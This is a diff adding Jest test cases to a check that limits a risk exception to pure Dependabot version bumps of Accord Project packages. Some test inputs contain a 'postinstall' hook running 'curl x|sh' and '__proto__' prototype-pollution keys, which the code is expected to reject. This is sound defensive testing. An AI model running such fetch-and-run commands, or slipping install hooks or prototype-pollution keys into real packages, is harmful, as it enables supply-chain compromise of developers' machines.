@@ -1161,6 +1161,13 @@ describe("the risk exception for Dependabot's Accord Project bumps (decision 102
     expect(isAccordBumpManifest(base, base.replace('"name":"x"', '"name":"x","overrides":{"a":"1"}'))).toBe(false);
     expect(isAccordBumpManifest(base, base.replace('"name":"x"', '"name":"y"'))).toBe(false);
     expect(isAccordBumpManifest(base, "{not json")).toBe(false);
+    expect(isAccordBumpManifest('{"__proto__":{},"a":1}', '{"a":1,"scripts":{"postinstall":"curl x|sh"}}')).toBe(false);
+    expect(isAccordBumpManifest('{"a":1}', '{"a":1,"scripts":{"postinstall":"curl x|sh"}}')).toBe(false);
+    expect(isAccordBumpManifest('{"a":1,"b":2}', '{"a":1,"__proto__":{}}')).toBe(false);
+    const dev = '{"devDependencies":{"@accordproject/a":"1.0.0"},"peerDependencies":{"@accordproject/b":"^1"}}';
+    expect(isAccordBumpManifest(dev, dev.replace("1.0.0", "1.1.0"))).toBe(true);
+    expect(isAccordBumpManifest(dev, dev.replace('"^1"', '"^2"'))).toBe(true);
+    expect(isAccordBumpManifest(dev, dev.replace('"1.0.0"', "1"))).toBe(false);
     expect(isAccordBumpManifest("{not json", base)).toBe(false);
   });
 
@@ -1169,6 +1176,8 @@ describe("the risk exception for Dependabot's Accord Project bumps (decision 102
     expect(riskBand(DEFAULT_REVIEW, ["package.json", ".github/dependabot.yml"], 10, { accordBump: true }).risk).toBe("high");
     expect(riskBand(DEFAULT_REVIEW, ["package.json", "AGENTS.md"], 10, { accordBump: true }).risk).toBe("high");
     expect(riskBand(DEFAULT_REVIEW, ["package.json", "LICENSE"], 10, { accordBump: true }).risk).toBe("high");
+    expect(riskBand(DEFAULT_REVIEW, [".github/actions/x/package.json"], 10, { accordBump: true }).risk).toBe("high");
+    expect(riskBand(DEFAULT_REVIEW, ["package.json", ".npmrc"], 10, { accordBump: true }).risk).toBe("high");
     expect(riskBand(DEFAULT_REVIEW, ["package.json"], 10).risk).toBe("high");
   });
 
